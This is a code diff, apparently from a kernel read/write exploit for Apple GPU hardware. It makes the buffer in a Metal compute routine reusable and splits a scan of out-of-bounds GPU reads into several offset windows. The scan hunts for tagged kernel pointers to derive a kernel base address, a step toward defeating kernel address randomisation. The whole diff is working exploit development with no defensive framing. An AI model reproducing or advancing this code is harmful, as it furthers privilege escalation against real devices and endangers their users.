@@ -15,6 +15,7 @@ static IOSurfaceRef gSurf = NULL;
 static id<MTLDevice> gDev = nil;
 static id<MTLCommandQueue> gQueue = nil;
 static id<MTLBuffer> gF1Buf = nil;
+static id<MTLBuffer> gScratchOutBuf = nil;
 static id<MTLComputePipelineState> gRd64Pso = nil;
 
 static uint64_t gAgxVa = 0;
@@ -273,43 +274,47 @@ static bool create_read_pipeline(void) {
     if (!rd64Func) return false;
 
     gRd64Pso = [gDev newComputePipelineStateWithFunction:rd64Func error:&err];
-    return (gRd64Pso != nil);
+    if (!gRd64Pso) return false;
+
+    gScratchOutBuf = [gDev newBufferWithLength:16 options:MTLResourceStorageModeShared];
+    return (gScratchOutBuf != nil);
 }
 
 static uint64_t raw_gpu_read64(int64_t delta, bool *out_ok) {
     if (out_ok) *out_ok = false;
-    if (!gF1Buf || !gRd64Pso || !gQueue) return 0;
+    if (!gF1Buf || !gRd64Pso || !gQueue || !gScratchOutBuf) return 0;
 
-    id<MTLBuffer> out = [gDev newBufferWithLength:16 options:MTLResourceStorageModeShared];
-    id<MTLCommandBuffer> cb = [gQueue commandBuffer];
-    id<MTLComputeCommandEncoder> enc = [cb computeCommandEncoder];
+    @autoreleasepool {
+        id<MTLCommandBuffer> cb = [gQueue commandBuffer];
+        id<MTLComputeCommandEncoder> enc = [cb computeCommandEncoder];
 
-    [enc setComputePipelineState:gRd64Pso];
-    [enc setBuffer:gF1Buf offset:0 atIndex:0];
-    [enc setBuffer:out offset:0 atIndex:1];
-    [enc setBytes:&delta length:sizeof(delta) atIndex:2];
-    [enc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
-    [enc endEncoding];
+        [enc setComputePipelineState:gRd64Pso];
+        [enc setBuffer:gF1Buf offset:0 atIndex:0];
+        [enc setBuffer:gScratchOutBuf offset:0 atIndex:1];
+        [enc setBytes:&delta length:sizeof(delta) atIndex:2];
+        [enc dispatchThreadgroups:MTLSizeMake(1, 1, 1) threadsPerThreadgroup:MTLSizeMake(1, 1, 1)];
+        [enc endEncoding];
 
-    [cb commit];
-    [cb waitUntilCompleted];
+        [cb commit];
+        [cb waitUntilCompleted];
 
-    if (cb.status == MTLCommandBufferStatusError || !out.contents) {
-        return 0;
+        if (cb.status == MTLCommandBufferStatusError || !gScratchOutBuf.contents) {
+            return 0;
+        }
+
+        uint64_t value = 0;
+        memcpy(&value, gScratchOutBuf.contents, sizeof(value));
+        if (out_ok) *out_ok = true;
+        return value;
     }
-
-    uint64_t value = 0;
-    memcpy(&value, out.contents, sizeof(value));
-    if (out_ok) *out_ok = true;
-    return value;
 }
 
-static uint64_t observe_kva_candidates(void) {
-    const int64_t kStartDelta = 0x10000;
-    const int64_t kEndDelta   = 0x40000;
-    const int64_t kStep       = 0x8;
-    const uint32_t kMaxLoggedNonZero = 32;
-
+static void scan_delta_window(int64_t startDelta,
+                             int64_t endDelta,
+                             int64_t step,
+                             const char *tag,
+                             uint32_t maxLoggedNonZero,
+                             uint64_t *outKvaCandidate) {
     uint64_t samples = 0;
     uint64_t nonZeroSamples = 0;
     uint32_t loggedNonZero = 0;
@@ -318,12 +323,12 @@ static uint64_t observe_kva_candidates(void) {
     uint64_t lastNonZeroDelta = 0;
     uint64_t lastNonZeroVal = 0;
 
-    for (int64_t delta = kStartDelta; delta < kEndDelta; delta += kStep) {
+    for (int64_t delta = startDelta; delta < endDelta; delta += step) {
         bool ok = false;
         uint64_t val = raw_gpu_read64(delta, &ok);
         if (!ok) {
-            observer_log(@"GPU okuma durdu (delta=0x%llx samples=%llu nonZero=%llu)",
-                         delta, samples, nonZeroSamples);
+            observer_log(@"[%s] GPU okuma durdu (delta=0x%llx samples=%llu nonZero=%llu)",
+                         tag, delta, samples, nonZeroSamples);
             break;
         }
         samples++;
@@ -339,31 +344,45 @@ static uint64_t observe_kva_candidates(void) {
             lastNonZeroVal = val;
             nonZeroSamples++;
 
-            if (loggedNonZero < kMaxLoggedNonZero) {
+            if (loggedNonZero < maxLoggedNonZero) {
                 loggedNonZero++;
-                observer_log(@"NonZero[%u/%llu] delta=0x%llx val=0x%llx untagged=0x%llx gpuDelta=0x%llx",
-                             loggedNonZero, nonZeroSamples,
+                observer_log(@"[%s] NonZero[%u/%llu] delta=0x%llx val=0x%llx untagged=0x%llx gpuDelta=0x%llx",
+                             tag, loggedNonZero, nonZeroSamples,
                              (uint64_t)delta, val, untagged,
                              (uint64_t)(val - gRawGpuVa));
             }
         }
 
-        if ((val & 0xFF00000000000000ULL) != 0 &&
+        if (outKvaCandidate && *outKvaCandidate == 0 &&
+            (val & 0xFF00000000000000ULL) != 0 &&
             (untagged >= 0xFFFFFFE000000000ULL) &&
             (untagged < 0xFFFFFFFFFFFF0000ULL) &&
             ((untagged & 0x7ULL) == 0)) {
-            observer_log(@"KVA adayı yakalandı! delta=0x%llx val=0x%llx untagged=0x%llx",
-                         delta, val, untagged);
-            return untagged - (uint64_t)delta;
+            uint64_t cand = untagged - (uint64_t)delta;
+            observer_log(@"[%s] KVA adayı yakalandı! delta=0x%llx val=0x%llx untagged=0x%llx base=0x%llx",
+                         tag, delta, val, untagged, cand);
+            *outKvaCandidate = cand;
         }
     }
 
-    observer_log(@"Tarama bitti (0x%llx..0x%llx); samples=%llu nonZero=%llu logged=%u first=(0x%llx:0x%llx) last=(0x%llx:0x%llx)",
-                 (uint64_t)kStartDelta, (uint64_t)kEndDelta,
+    observer_log(@"[%s] Tarama bitti (0x%llx..0x%llx step=0x%llx); samples=%llu nonZero=%llu logged=%u first=(0x%llx:0x%llx) last=(0x%llx:0x%llx)",
+                 tag, (uint64_t)startDelta, (uint64_t)endDelta, (uint64_t)step,
                  samples, nonZeroSamples, loggedNonZero,
                  firstNonZeroDelta, firstNonZeroVal,
                  lastNonZeroDelta, lastNonZeroVal);
-    return 0;
+}
+
+static uint64_t observe_kva_candidates(void) {
+    uint64_t kvaCandidate = 0;
+
+    /* 1) Bilinen kümelerin yakın planı (0x18000..0x18100 ve 0x37f00..0x38100) */
+    scan_delta_window(0x18000, 0x18100, 0x8, "win18k", 32, &kvaCandidate);
+    scan_delta_window(0x37f00, 0x38100, 0x8, "win38k", 32, &kvaCandidate);
+
+    /* 2) Daha geniş özet taraması (0x10000..0x80000, 0x40 adımlı) */
+    scan_delta_window(0x10000, 0x80000, 0x40, "wide80k", 24, &kvaCandidate);
+
+    return kvaCandidate;
 }
 
 int krw_init(void) {
@@ -512,6 +531,7 @@ void krw_cleanup(void) {
         CFRelease(gSurf);
         gSurf = NULL;
     }
+    gScratchOutBuf = nil;
     gF1Buf = nil;
     gRd64Pso = nil;
     gQueue = nil;
